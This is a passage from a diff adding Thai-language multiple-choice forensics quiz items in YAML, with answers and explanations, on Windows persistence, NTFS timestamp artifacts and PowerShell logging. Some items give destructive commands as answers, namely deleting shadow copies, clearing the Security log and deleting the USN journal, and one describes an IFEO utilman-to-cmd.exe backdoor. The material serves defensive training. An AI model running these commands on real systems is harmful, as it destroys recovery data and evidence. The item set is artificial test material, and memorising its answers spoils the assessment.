+      - สั่ง shutdown ตามปกติก่อนเพื่อให้ Shimcache ถูกเขียนลงดิสก์ แล้วจึงเก็บ memory ภายหลัง
+    why: |
+      Shimcache ถูกเก็บใน memory ระหว่างที่เครื่องทำงาน และถูกเขียนลง SYSTEM hive ตอน shutdown การดึงปลั๊กจึงทำให้รายการล่าสุดหายไป และการ save hive ตอนนี้ก็ยังไม่มีรายการเหล่านั้น การเก็บ memory ก่อนรักษาทั้ง Shimcache และหลักฐานที่หายง่ายอื่นตามลำดับความผันผวน การ shutdown ก่อนทำให้ memory หายไปทั้งหมด
+  # ---------------- windows-persistence
+  - c: windows-persistence
+    d: 1
+    f: concept-check
+    q: |
+      WMI permanent event subscription ที่ใช้เป็น persistence ประกอบด้วย object สามชนิดใด
+    a: "`__EventFilter`, `__EventConsumer` และ `__FilterToConsumerBinding`"
+    x:
+      - "`__InstanceCreationEvent`, `Win32_Process` และ `Win32_Service`"
+      - "`__EventFilter`, `__ScheduledTask` และ `__TaskTrigger`"
+      - "`__Namespace`, `__EventConsumer` และ `__Provider`"
+    why: |
+      Filter กำหนดเงื่อนไข consumer (เช่น `CommandLineEventConsumer`) กำหนดสิ่งที่จะทำ และ binding ผูกสองอย่างเข้าด้วยกัน ทั้งหมดอยู่ใน namespace `root\subscription` `__InstanceCreationEvent` และ `Win32_Process` เป็น class ที่ filter อาจอ้างถึง แต่ไม่ใช่ส่วนประกอบของ subscription
+
+  - c: windows-persistence
+    d: 1
+    f: concept-check
+    q: |
+      ถ้ามีค่า `Debugger` ใต้ `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe` จะเกิดอะไรเมื่อมีการเรียก `sethc.exe`
+    a: Windows รันโปรแกรมที่ระบุใน `Debugger` แทน โดยส่งชื่อ sethc.exe เป็น argument
+    x:
+      - Windows รัน sethc.exe ตามปกติ แล้วแนบ debugger เข้าไปหลังจากโหลดเสร็จแล้ว
+      - Windows บล็อก sethc.exe และบันทึก Event 4688 ว่าการรันถูกปฏิเสธโดย policy
+      - Windows โหลด DLL ที่ระบุใน `Debugger` เข้าไปใน process ของ sethc.exe ทุกครั้ง
+    why: |
+      IFEO `Debugger` ทำให้ระบบเรียกโปรแกรมที่ระบุแทน exe เป้าหมาย ผู้โจมตีใช้กับ `sethc.exe` หรือ `utilman.exe` เพื่อเปิด shell ที่หน้า logon screen การโหลด DLL เข้า process เป็นเทคนิคอื่น เช่น DLL hijacking
+
+  - c: windows-persistence
+    d: 1
+    f: concept-check
+    q: |
+      Windows เก็บนิยามของ scheduled task (รูปแบบ XML) ไว้ในโฟลเดอร์ใดบนดิสก์
+    a: "`C:\\Windows\\System32\\Tasks\\`"
+    x:
+      - "`C:\\Windows\\Prefetch\\`"
+      - "`C:\\Windows\\System32\\wbem\\Repository\\`"
+      - "`C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\`"
+    why: |
+      Task แต่ละตัวมีไฟล์ XML ใน `C:\Windows\System32\Tasks\` และมีข้อมูลคู่กันใน registry ใต้ `Schedule\TaskCache` โฟลเดอร์ `wbem\Repository` เก็บ WMI repository รวมถึง WMI subscription ส่วนโฟลเดอร์ StartUp เป็นกลไก persistence อีกแบบ
+
+  - c: windows-persistence
+    d: 1
+    f: concept-check
+    q: |
+      ค่า `Start` = `2` ใต้ `HKLM\SYSTEM\CurrentControlSet\Services\<name>` หมายถึงอะไร
+    a: service เริ่มอัตโนมัติเมื่อระบบบูต (automatic)
+    x:
+      - service เริ่มเมื่อมีผู้สั่งเท่านั้น (manual)
+      - service ถูกปิดใช้งานและจะไม่รัน (disabled)
+      - service เป็น driver ที่โหลดโดย boot loader
+    why: |
+      ค่า Start: 0 = boot, 1 = system, 2 = automatic, 3 = manual (demand), 4 = disabled service ที่ไม่รู้จักและตั้งเป็น 2 จะกลับมารันทุกครั้งที่บูต จึงเป็น persistence ที่ต้องตรวจ ImagePath และ signer
+
+  - c: windows-persistence
+    d: 2
+    f: artifact-analysis
+    q: |
+      Sysmon บนเครื่อง `WS-RCP01`:
+
+      ```text
+      EventID: 13
+      EventType: SetValue
+      UtcTime: 2026-11-07 15:02:44.913
+      Image: C:\Windows\System32\reg.exe
+      TargetObject: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\utilman.exe\Debugger
+      Details: C:\Windows\System32\cmd.exe
+      ```
+
+      ข้อใดอธิบายผลของการตั้งค่านี้ได้ถูกต้องที่สุด
+    a: กดปุ่ม Ease of Access ที่หน้า logon แล้วจะได้ cmd.exe ในสิทธิ์ SYSTEM ทันที
+    x:
+      - utilman.exe จะถูก debug ด้วย cmd.exe เพื่อเก็บ crash dump ทุกครั้งที่โปรแกรมล่ม
+      - cmd.exe จะรันทุกครั้งที่ผู้ใช้ logon เหมือนรายการใน Run key ของ HKLM ทั่วไป
+      - utilman.exe จะโหลด cmd.exe เป็น DLL แทน DLL จริงตามลำดับการค้นหาของ Windows
+    why: |
+      IFEO `Debugger` ทำให้การเรียก `utilman.exe` (ซึ่ง winlogon เรียกในสิทธิ์ SYSTEM เมื่อกด Ease of Access) กลายเป็นการรัน `cmd.exe` แทน นี่คือ accessibility backdoor การตั้งค่านี้ต้องใช้สิทธิ์ admin เพราะอยู่ใต้ HKLM มันไม่ได้ทำงานตอน logon เหมือน Run key และไม่ใช่ DLL hijacking
+
+  - c: windows-persistence
+    d: 2
+    f: artifact-analysis
+    q: |
+      Sysmon Event 7 บนเครื่องหลายเครื่อง:
+
+      ```text
+      EventID: 7
+      Image: C:\ProgramData\Contoso\Updater\ContosoUpdater.exe
+      ImageLoaded: C:\ProgramData\Contoso\Updater\version.dll
+      Signed: false
+      Signature: -
+      ```
+
+      `ContosoUpdater.exe` ถูก sign โดยผู้ผลิตอย่างถูกต้อง และ `version.dll` ของจริงอยู่ใน `C:\Windows\System32\` โฟลเดอร์ใน `C:\ProgramData` นี้ผู้ใช้ทั่วไปเขียนได้ เทคนิคใดน่าจะเกิดขึ้น
+    a: DLL search-order hijacking ด้วย DLL ปลอมที่วางข้าง exe ที่ถูก sign
+    x:
+      - IFEO persistence ที่ตั้งให้ ContosoUpdater.exe เรียก debugger ทุกครั้งที่รัน
+      - การอัปเดตตามปกติที่ผู้ผลิตส่ง DLL รุ่นใหม่มาพร้อมกับตัว updater
+      - WMI event consumer ที่สั่งให้ updater โหลด DLL จาก WMI repository
+    why: |
+      Windows ค้น DLL ในโฟลเดอร์ของแอปก่อน System32 สำหรับ DLL ที่ไม่อยู่ใน KnownDLLs DLL ไม่ signed ชื่อเดียวกับ DLL ระบบในโฟลเดอร์ที่เขียนได้ข้าง exe ที่ signed จึงเป็นรูปแบบของ search-order hijacking การอัปเดตจริงจากผู้ผลิตมักมาพร้อม signature และไม่ใช้ชื่อ DLL ระบบ
+
+  - c: windows-persistence
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      บนเครื่อง `WS-HR03` พบ persistence สองจุดที่ตั้งในวันเดียวกัน: service ใหม่ชื่อ `WinTelemetrySvc` (ImagePath ใน `C:\ProgramData\`) และ WMI subscription ใน `root\subscription` สมมติฐานใดได้รับการสนับสนุนดีที่สุด
+    a: ผู้โจมตีได้สิทธิ์ระดับ admin (administrator) บนเครื่องนี้แล้ว
+    x:
+      - ผู้โจมตีมีแค่สิทธิ์ผู้ใช้ทั่วไป เพราะยังใช้โฟลเดอร์ ProgramData
+      - persistence ทั้งสองมาจากซอฟต์แวร์ที่ผู้ใช้ติดตั้งเองตามปกติ
+      - ผู้โจมตียังไม่เคยรันคำสั่งบนเครื่องนี้โดยตรงเลยแม้แต่ครั้งเดียว
+    why: |
+      การสร้าง service และ WMI permanent subscription ต้องใช้สิทธิ์ admin สมมติฐานนี้จึงทำให้ต้องขยาย scope ไปยัง credential ระดับ admin ที่อาจถูกขโมย `C:\ProgramData` เขียนได้โดยผู้ใช้ทั่วไปก็จริง แต่ตำแหน่งไฟล์ไม่ได้ลบล้างสิทธิ์ที่ต้องใช้ในการสร้าง service
+
+  - c: windows-persistence
+    d: 2
+    f: scenario-decision
+    q: |
+      พบ Run key ที่ชี้ไปยัง `C:\Users\nattaya\AppData\Roaming\Microsoft\OneDriveUpdate.exe` (ไม่ signed) บน `WS-HR03` ยังไม่รู้ว่ามีเครื่องอื่นได้รับผลกระทบหรือไม่ ขั้นต่อไปที่ดีที่สุดคืออะไร
+    a: บันทึก value, last write time และ hash ไว้ แล้วใช้เป็น IOC ค้นทั่วองค์กรก่อนกำจัด
+    x:
+      - ลบ Run key และไฟล์ทันที แล้วปิดเคสเมื่อเครื่องรีสตาร์ทแล้วไม่มี alert ใหม่เกิดขึ้น
+      - reimage เครื่อง WS-HR03 ทันที เพราะยืนยันการติดเชื้อแล้ว และไม่จำเป็นต้องหาเพิ่ม
+      - เพิ่ม hash ลง antivirus ให้ลบไฟล์เอง แล้วถือว่าเหตุการณ์จบเมื่อลบได้ครบทุกเครื่อง
+    why: |
+      persistence ที่พบเป็นทั้งหลักฐานเวลาและ IOC สำหรับ scoping การลบหรือ reimage ทันทีทำลายหลักฐานและเตือนผู้โจมตี ขณะที่ยังไม่รู้ว่ามีเครื่องอื่นหรือ persistence ชนิดอื่น การเก็บรายละเอียดและ sweep ทั่วองค์กรก่อน ทำให้การกำจัดครอบคลุมทุกจุดในครั้งเดียว
+
+  - c: windows-persistence
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      หลังลบ Run key และไฟล์ `C:\ProgramData\svc\upd.exe` ออกจากเครื่อง หลัง reboot ไฟล์เดิมกลับมาและเริ่ม beacon อีก สมมติฐานคือ "มี persistence อีกกลไกที่วางไฟล์กลับมา" หลักฐานใดช่วยหากลไกนั้นได้ตรงที่สุด
+    a: Sysmon Event 11 ของ `upd.exe` ที่ระบุ `Image` ของ process ที่สร้างไฟล์
+    x:
+      - Prefetch ของ `UPD.EXE` ที่แสดง run count เพิ่มขึ้นหลังจาก reboot ครั้งล่าสุด
+      - Amcache ที่มี SHA1 ของ `upd.exe` ตรงกับไฟล์เดิมที่ลบไปก่อนหน้านี้
+      - Event 4624 LogonType 2 ของผู้ใช้ที่ logon เข้าเครื่องหลังจาก reboot
+    why: |
+      Sysmon 11 บันทึก process ที่สร้างไฟล์ จึงชี้ไปยังตัวที่วางไฟล์กลับ (เช่น `WmiPrvSE.exe` จาก WMI consumer หรือ `svchost.exe` จาก task) Prefetch และ Amcache ยืนยันว่าไฟล์รันและเป็นไฟล์เดิม ซึ่งรู้อยู่แล้วและไม่บอกต้นทาง
+
+  - c: windows-persistence
+    d: 3
+    f: artifact-analysis
+    q: |
+      `schtasks /query` บน `SRV-WEB02` ไม่แสดง task ที่น่าสงสัยเลย แต่ใน registry ที่เก็บมาพบ:
+
+      ```text
+      HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\GoogleUpdateCheck
+        Id     REG_SZ  {6E1C2A3F-9B57-4D2C-8A1E-3F5B7C9D0E21}
+        Index  REG_DWORD  0x3
+        (ไม่มีค่า SD)
+      ```
+
+      และ TaskScheduler/Operational มี Event 106 (task registered) ชื่อ `\GoogleUpdateCheck` เมื่อสัปดาห์ก่อน ข้อสรุปใดถูกต้องที่สุด
+    a: task ยังอยู่และอาจยังทำงาน แต่ถูกซ่อนจากการ query ปกติโดยการลบค่า SD
+    x:
+      - task ถูกลบไปแล้ว key ที่เหลืออยู่เป็นแค่ร่องรอยที่ไม่มีผลต่อระบบอีก
+      - task เป็นของ Google Update จริง เพราะชื่อและตำแหน่งตรงกับซอฟต์แวร์นั้น
+      - task ไม่เคยถูกสร้างสำเร็จ เพราะ schtasks ไม่แสดงและไม่มีค่า SD ใน key
+    why: |
+      task ที่ถูกลบค่า `SD` (security descriptor) ใน `TaskCache\Tree` จะไม่ปรากฏใน `schtasks /query` แต่ยังลงทะเบียนอยู่ Event 106 ยืนยันว่า task ถูกสร้างจริง ชื่อที่เลียนแบบซอฟต์แวร์ที่รู้จักไม่ใช่หลักฐานว่าถูกต้อง ต้องตรวจ action ใน `TaskCache\Tasks\{Id}` และ Event 200/201
+
+  - c: windows-persistence
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      บน `WS-ACC12` Sysmon 1 แสดง `powershell.exe` ที่มี `ParentImage: C:\Windows\System32\wbem\WmiPrvSE.exe` เกิดขึ้นเป็นระยะ ไม่พบ Run key หรือ task ที่ผิดปกติ มีสองสมมติฐาน: H1 มี WMI permanent event subscription บนเครื่อง, H2 มีผู้สั่ง WMI ระยะไกลจากเครื่องอื่นทุกครั้ง หลักฐานใดแยกสองสมมติฐานได้ดีที่สุด
+    a: binding ใน `root\subscription` และ 4624 type 3 จากเครื่องอื่นก่อนแต่ละครั้ง
+    x:
+      - "`ParentImage` ของ powershell.exe ในทุกครั้งที่เกิด ซึ่งเป็น `WmiPrvSE.exe` เสมอ"
+      - hash ของ `powershell.exe` ที่ถูกรันในแต่ละครั้งที่เกิดเหตุการณ์บนเครื่องนี้
+      - IntegrityLevel ของ powershell.exe ซึ่งเป็น System ในทุกครั้งที่ถูกสร้างขึ้น
+    why: |
+      ทั้งสองสมมติฐานทำให้ `WmiPrvSE.exe` เป็น parent ได้ และ hash ของ powershell.exe ก็เหมือนกัน จึงไม่ diagnostic H1 คาดว่าจะพบ `__FilterToConsumerBinding` ใน `root\subscription` โดยไม่ต้องมี logon จากภายนอก H2 คาดว่าจะเห็น network logon (4624 type 3) จากเครื่องที่สั่งก่อนแต่ละครั้ง หลักฐานคู่นี้จึงแยกได้
+
+  - c: windows-persistence
+    d: 3
+    f: prioritization
+    q: |
+      บนเครื่องที่ยังมี C2 ทำงาน ทีมพบ persistence สี่จุด (Run key, service, scheduled task, WMI subscription) และยังไม่รู้ว่ามีเครื่องอื่นติดหรือไม่ ลำดับใดเหมาะสมที่สุด
+    a: เก็บหลักฐานและ IOC → sweep ทั้งองค์กร → กำจัดทุกจุดพร้อมกันในรอบเดียว → เฝ้าดูต่อ
+    x:
+      - ลบ persistence ที่อันตรายที่สุดก่อนทันที → เก็บหลักฐานที่เหลือ → sweep ทั้งองค์กร → เฝ้าดูต่อ
+      - กำจัดทั้งสี่จุดบนเครื่องนี้ทันที → reboot → sweep ทั้งองค์กรหากพบ alert ใหม่ → ปิดเคส
+      - sweep ทั้งองค์กรก่อน → reimage ทุกเครื่องที่เจอ → เก็บหลักฐานจากเครื่องที่เหลือ → ปิดเคส
+    why: |
+      ผู้โจมตีที่ตั้ง persistence หลายจุดมักมีเครื่องอื่นด้วย การเก็บหลักฐานก่อนทำให้มี IOC ไป sweep และมี timeline การกำจัดทีละจุดหรือทีละเครื่องเตือนผู้โจมตีให้เปลี่ยนวิธี จึงควรกำจัดพร้อมกันหลังรู้ scope การ reimage ก่อนเก็บหลักฐานทำลายข้อมูลที่ต้องใช้หาต้นเหตุ
+
+  # ---------------- ntfs-artifacts
+  - c: ntfs-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      ใน `$MFT` attribute ใดที่เครื่องมือ timestomping แก้เวลาได้ง่ายจาก user mode ผ่าน API อย่าง `SetFileTime`
+    a: "`$STANDARD_INFORMATION` (0x10)"
+    x:
+      - "`$FILE_NAME` (0x30)"
+      - "`$DATA` (0x80)"
+      - "`$INDEX_ROOT` (0x90)"
+    why: |
+      เวลาใน `$STANDARD_INFORMATION` คือเวลาที่ Explorer แสดง และแก้ได้ผ่าน API ของ user mode ส่วน `$FILE_NAME` ถูกตั้งโดย kernel ตอนสร้าง ย้าย หรือเปลี่ยนชื่อ จึงใช้เทียบเพื่อจับ timestomp `$DATA` และ `$INDEX_ROOT` ไม่ได้เก็บชุดเวลา MACB
+
+  - c: ntfs-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      ตัวย่อ MACB ในการวิเคราะห์เวลาไฟล์ NTFS หมายถึงอะไร
+    a: Modified, Accessed, MFT entry Changed, Born
+    x:
+      - Modified, Archived, Copied, Backed up
+      - Moved, Accessed, Copied, Booted
+      - Modified, Attributes, Created, Backed up
+    why: |
+      NTFS เก็บเวลาสี่ค่าในแต่ละชุด: เนื้อไฟล์ถูกแก้ (M), ถูกเข้าถึง (A), MFT record ถูกเปลี่ยน (C) และถูกสร้าง (B) ทั้งใน `$SI` และ `$FN` NTFS ไม่มีเวลา copy หรือ backup แยกต่างหาก
+
+  - c: ntfs-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      Artifact ใดบันทึกโฟลเดอร์ที่ผู้ใช้เปิดผ่าน Explorer รวมถึงโฟลเดอร์บน USB หรือ network share ที่ไม่ได้เชื่อมต่อแล้ว
+    a: Shellbags
+    x:
+      - "`$LogFile`"
+      - Prefetch
+      - Volume Shadow Copies
+    why: |
+      Shellbags อยู่ใน `UsrClass.dat` และ `NTUSER.DAT` ของผู้ใช้ และเก็บโฟลเดอร์ที่เคยถูกเปิดแม้โฟลเดอร์หรืออุปกรณ์จะไม่อยู่แล้ว จึงผูกการเข้าถึงกับผู้ใช้ `$LogFile` เป็น transaction log ของระบบไฟล์ และ Prefetch เป็นหลักฐานการรันโปรแกรม
+
+  - c: ntfs-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      ก่อนเข้ารหัสไฟล์ ransomware มักรันคำสั่งใดเพื่อลบ Volume Shadow Copies
+    a: "`vssadmin delete shadows /all /quiet`"
+    x:
+      - "`wevtutil cl Security`"
+      - "`fsutil usn deletejournal /d C:`"
+      - "`cipher /w:C:\\`"
+    why: |
+      `vssadmin delete shadows` ลบ snapshot ที่ใช้กู้ไฟล์รุ่นเก่า การเห็นคำสั่งนี้ใน 4688 หรือ Sysmon 1 จึงเป็นสัญญาณเตือนสำคัญ `wevtutil cl` ล้าง event log, `fsutil usn deletejournal` ลบ change journal และ `cipher /w` เขียนทับพื้นที่ว่าง ทั้งหมดเป็น anti-forensics คนละแบบ
+
+  - c: ntfs-artifacts
+    d: 2
+    f: artifact-analysis
+    q: |
+      MFTECmd แสดงไฟล์ `budget_q4.xlsx` บนเครื่องผู้ใช้:
+
+      ```text
+      Created0x10:      2026-11-02 10:05:33.4412871
+      LastModified0x10: 2025-06-11 08:21:09.1027734
+      Created0x30:      2026-11-02 10:05:33.4412871
+      ```
+
+      ข้อใดตีความได้ถูกต้องที่สุด
+    a: เข้ากับการ copy ไฟล์มาวางเมื่อ 2026-11-02 และไม่ใช่สัญญาณของ timestomp
+    x:
+      - เป็นสัญญาณ timestomp เพราะ Created ใหม่กว่า Modified ซึ่งไม่ควรเกิดขึ้นได้เลย
+      - ไฟล์ถูกแก้เนื้อหาครั้งล่าสุดหลังจากที่ถูกสร้างขึ้นบนเครื่องนี้แล้ว
+      - ไฟล์ถูกสร้างเมื่อ 2025-06-11 แล้วถูกย้ายมาจากโฟลเดอร์อื่นในดิสก์เดียวกัน
+    why: |
+      เมื่อ copy ไฟล์ Modified ติดมาจากต้นฉบับ แต่ Created เป็นเวลาที่ copy จึงเห็น Created ใหม่กว่า Modified ได้ตามปกติ `$SI` และ `$FN` Created ตรงกันและมีวินาทีย่อยครบ ไม่มีสัญญาณของการแก้เวลา Modified ที่เก่ากว่าก็ไม่ได้แปลว่าถูกแก้หลังสร้าง
+
+  - c: ntfs-artifacts
+    d: 2
+    f: artifact-analysis
+    q: |
+      ผล MFTECmd จาก `$J` (`$UsnJrnl`) บนเซิร์ฟเวอร์ไฟล์:
+
+      ```text
+      UpdateTimestamp              Name          UpdateReasons
+      2026-11-03 18:31:02.114      loot.7z       FileCreate
+      2026-11-03 18:31:02.116      loot.7z       DataExtend|FileCreate
+      2026-11-03 18:52:47.903      loot.7z       DataExtend|FileCreate|Close
+      2026-11-03 19:44:10.551      loot.7z       FileDelete|Close
+      ```
+
+      ปัจจุบันไม่มีไฟล์ `loot.7z` บนดิสก์ ข้อใดสรุปได้ถูกต้อง
+    a: ไฟล์ถูกสร้าง เขียนข้อมูลราว 20 นาที แล้วถูกลบเมื่อ 19:44น.
+    x:
+      - ไฟล์ถูกส่งออกนอกองค์กรเมื่อ 19:44 แล้วจึงถูกลบโดยอัตโนมัติ
+      - ไฟล์ไม่เคยมีข้อมูลจริง เพราะไม่มีรายการ DataOverwrite เลย
+      - ไฟล์ถูก ransomware เข้ารหัสแล้วเปลี่ยนชื่อเป็นนามสกุลอื่น
+    why: |
+      USN journal บันทึกการสร้าง การเพิ่มข้อมูล (DataExtend) การปิด และการลบ จึงยืนยันวงจรชีวิตของไฟล์ได้แม้ไฟล์หายไปแล้ว แต่มันไม่บอกว่าไฟล์ถูกส่งออกไปที่ไหน ซึ่งต้องใช้ network evidence หรือ SRUM ไม่มีรายการ rename จึงไม่มีหลักฐานการเปลี่ยนนามสกุล
+
+  - c: ntfs-artifacts
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      สมมติฐาน: "ผู้โจมตีแก้เวลาของ `C:\Windows\System32\wbemsvc.dll` ให้ดูเหมือนไฟล์ระบบเก่า" ข้อสังเกตชุดใดสนับสนุนสมมติฐานนี้ได้ดีที่สุด
+    a: "`$SI` Created เก่ากว่า `$FN` Created และวินาทีย่อยของ `$SI` เป็นศูนย์"
+    x:
+      - "`$SI` Created ใหม่กว่า `$SI` Modified ของไฟล์เดียวกันอยู่หลายเดือน"
+      - "Accessed time ของไฟล์เป็นวันเดียวกับวันที่ติดตั้ง Windows บนเครื่องนี้"
+      - "ไฟล์มีขนาดเล็กกว่า DLL อื่นในโฟลเดอร์ System32 ส่วนใหญ่อย่างเห็นได้ชัด"
+    why: |
+      `$FN` ถูกตั้งโดย kernel ตอนสร้างไฟล์ ถ้า `$SI` บอกว่าเก่ากว่านั้นแสดงว่า `$SI` ถูกแก้ และวินาทีย่อยเป็นศูนย์เป็นลักษณะของเครื่องมือที่ตั้งเวลาระดับวินาที Created ใหม่กว่า Modified เกิดได้ตามปกติจากการ copy และ Accessed time ไม่น่าเชื่อถือพอจะใช้เป็นหลักฐาน
+
+  - c: ntfs-artifacts
+    d: 2
+    f: scenario-decision
+    also: [disk-imaging]
+    q: |
+      ได้รับ disk image ของ `WS-FIN07` แล้ว และเครื่องต้นฉบับถูกเก็บไว้ในห้องหลักฐาน นักวิเคราะห์คนหนึ่งเสนอให้เปิดเครื่องต้นฉบับแล้วดูวันที่ของไฟล์ใน Explorer เพื่อตอบผู้บริหารให้เร็ว วิธีใดเหมาะสมที่สุด
+    a: parse `$MFT` จาก disk image ที่ mount แบบ read-only แล้วตอบผู้บริหารจากผลนั้น
+    x:
+      - เปิดเครื่องต้นฉบับดู Explorer อย่างระวัง เพราะการเปิดดูเฉย ๆ ไม่ได้เปลี่ยน metadata
+      - copy ไฟล์ที่สนใจจากเครื่องต้นฉบับไป USB แล้วดูวันที่บนเครื่องวิเคราะห์แทน
+      - ใช้ `dir /tc` บนเครื่องต้นฉบับ เพราะคำสั่งนี้แสดง `$FN` Created ได้โดยตรง
+    why: |
+      การบูตและใช้งานเครื่องต้นฉบับเปลี่ยน metadata, log และ artifact จำนวนมาก และ Explorer หรือ `dir` แสดงเฉพาะ `$SI` ที่อาจถูกแก้ การ copy ไฟล์ก็ทำให้ Created ของสำเนาเปลี่ยน การทำงานบน image แบบ read-only รักษาหลักฐานและได้ทั้ง `$SI` และ `$FN`
+
+  - c: ntfs-artifacts
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      หลังเหตุ ransomware ทีมตั้งสมมติฐานว่า "กู้ไฟล์ต้นฉบับจาก Volume Shadow Copies ได้" ข้อสังเกตใด **หักล้าง** สมมติฐานนี้ได้ชัดที่สุด
+    a: "ไม่พบ snapshot เหลือ และมี 4688 ของ `vssadmin delete shadows` ก่อนเข้ารหัส"
+    x:
+      - ไฟล์ที่ถูกเข้ารหัสมีนามสกุลใหม่และมี ransom note อยู่ในทุกโฟลเดอร์ของเครื่อง
+      - Prefetch ของ `VSSVC.EXE` มี run count สูงในช่วงหลายวันก่อนเกิดเหตุ
+      - USN journal มีรายการ RenameNewName ของไฟล์ผู้ใช้จำนวนมากในคืนนั้น
+    why: |
+      การไม่มี snapshot เหลืออยู่ร่วมกับหลักฐานว่ามีผู้ลบโดยตั้งใจหักล้างสมมติฐานโดยตรง นามสกุลใหม่และ rename จำนวนมากบอกว่าไฟล์ถูกเข้ารหัส ซึ่งเข้ากับทั้งกรณีที่กู้ได้และกู้ไม่ได้ การที่ `VSSVC.EXE` เคยรันกลับเข้ากับการมี snapshot มากกว่า
+
+  - c: ntfs-artifacts
+    d: 3
+    f: artifact-analysis
+    q: |
+      ผลจาก `$J` บน `WS-ENG21` (ย่อ):
+
+      ```text
+      UpdateTimestamp          Name                UpdateReasons
+      2026-11-04 21:10:05.201  design_spec.docx    RenameOldName
+      2026-11-04 21:10:05.201  AAAAAAAAAAAAAAAAA   RenameNewName
+      2026-11-04 21:10:05.203  AAAAAAAAAAAAAAAAA   RenameOldName
+      2026-11-04 21:10:05.203  BBBBBBBBBBBBBBBBB   RenameNewName
+      ...      (ต่อเนื่องจนถึง ZZZZZZZZZZZZZZZZZ)
+      2026-11-04 21:10:05.297  ZZZZZZZZZZZZZZZZZ   FileDelete|Close
+      ```
+
+      ข้อใดสรุปได้ดีที่สุดและเป็นก้าวต่อไปที่เหมาะสม
+    a: secure delete แบบ SDelete; ชื่อเดิมยังอยู่ใน journal ควรหา Prefetch ของเครื่องมือลบ
+    x:
+      - ไฟล์ถูก ransomware เข้ารหัสทีละรอบ; ควรหา ransom note และนามสกุลใหม่ในโฟลเดอร์เดียวกันก่อน
+      - Windows Defender กักกันไฟล์และเปลี่ยนชื่อ; ควรเปิด quarantine เพื่อกู้ไฟล์ต้นฉบับกลับมาใช้
+      - ไฟล์ถูก sync ขึ้น OneDrive หลายเวอร์ชัน; ควรกู้เวอร์ชันเก่าจาก cloud ก่อนทำอย่างอื่นทั้งหมด
+    why: |
+      การเปลี่ยนชื่อไล่ตัวอักษรซ้ำ ๆ แล้วลบภายในเสี้ยววินาทีเป็นรูปแบบของเครื่องมือ secure delete อย่าง SDelete ที่เขียนทับเนื้อไฟล์และเปลี่ยนชื่อเพื่อลบร่องรอยชื่อ แต่ `RenameOldName` รายการแรกยังเก็บชื่อเดิมไว้ การยืนยันว่าเครื่องมือใดถูกรันและโดยใครต้องใช้ evidence of execution อย่าง Prefetch ส่วน ransomware ไม่ได้ลบไฟล์ในลักษณะนี้
+
+  - c: ntfs-artifacts
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      DLL ต้องสงสัยใน `C:\Windows\System32\` มีเวลา `$SI` และ `$FN` ตรงกันทั้งหมดเป็นปี 2019 แต่ `$UsnJrnl` มี `FileCreate` ของชื่อนี้ ด้วย MFT entry และ sequence number เดียวกับไฟล์ปัจจุบัน เมื่อ 2026-11-02 สมมติฐานใดได้รับการสนับสนุนดีที่สุด
+    a: ไฟล์ถูกสร้างเมื่อ 2026-11-02 และเวลาทั้ง `$SI` และ `$FN` ถูกปลอมภายหลัง
+    x:
+      - ไฟล์เป็นของระบบจากปี 2019 และ USN journal บันทึกรายการนี้ผิดพลาดไปเอง
+      - ไฟล์เป็นของระบบที่ Windows Update เขียนทับเนื้อหาไว้เมื่อ 2026-11-02
+      - การที่ `$SI` และ `$FN` ตรงกันพิสูจน์ว่าไม่มีการแก้เวลา จึงควรเชื่อปี 2019
+    why: |
+      USN journal บันทึกการสร้าง record นั้นจริงในปี 2026 ซึ่งขัดกับเวลาใน `$MFT` ทั้งสองชุด คำอธิบายที่เข้ากับหลักฐานทั้งหมดคือการปลอมเวลาแบบที่ทำให้ `$FN` ถูกตั้งด้วย (เช่น timestomp แล้วย้ายหรือเปลี่ยนชื่อ) การที่ `$SI` และ `$FN` ตรงกันไม่ได้พิสูจน์ว่าไม่มี timestomp และการเขียนทับเนื้อหาจะไม่สร้าง `FileCreate` ใหม่ให้ record เดิม
+
+  - c: ntfs-artifacts
+    d: 3
+    f: prioritization
+    q: |
+      เหตุเกิดเมื่อสองสัปดาห์ก่อน ผู้โจมตีสร้างและลบไฟล์บนเซิร์ฟเวอร์ไฟล์ที่ใช้งานหนักตลอดเวลา และเครื่องยังให้บริการอยู่ ทีมต้องการหลักฐานการสร้างและลบไฟล์ในช่วงนั้น artifact ใดควรเก็บด่วนที่สุดเพราะมีค่าและเสี่ยงหายจากการวนเขียนทับ
+    a: "`$UsnJrnl:$J` พร้อม `$MFT`"
+    x:
+      - "`$LogFile` เพราะครอบคลุมเหตุการณ์สองสัปดาห์ได้ละเอียดที่สุด"
+      - Shellbags ของผู้ดูแลระบบทุกคนบนเซิร์ฟเวอร์ไฟล์
+      - Accessed time ของไฟล์ทั้งหมดในโฟลเดอร์ที่ถูกแตะต้อง
+    why: |
+      `$UsnJrnl` มีขนาดจำกัดและวนเขียนทับ บนเซิร์ฟเวอร์ที่เขียนไฟล์ตลอดเวลาข้อมูลเก่าหายเร็ว จึงต้องเก็บก่อนพร้อม `$MFT` ที่ใช้แปลง reference `$LogFile` ครอบคลุมช่วงเวลาสั้นกว่ามาก จึงไม่น่าจะยังมีเหตุการณ์เมื่อสองสัปดาห์ก่อน Shellbags ไม่วนทับเร็วและไม่ได้บันทึกการสร้างหรือลบไฟล์ ส่วน Accessed time ไม่น่าเชื่อถือ
+  # ---------------- powershell-lolbins
+  - c: powershell-lolbins
+    d: 1
+    f: concept-check
+    q: |
+      Event ID ใดใน log `Microsoft-Windows-PowerShell/Operational` ที่บันทึกเนื้อหาของ script block ที่ถูกส่งให้ engine รัน (Script Block Logging)
+    a: "4104"
+    x:
+      - "4103"
+      - "4688"
+      - "400"
+    why: |
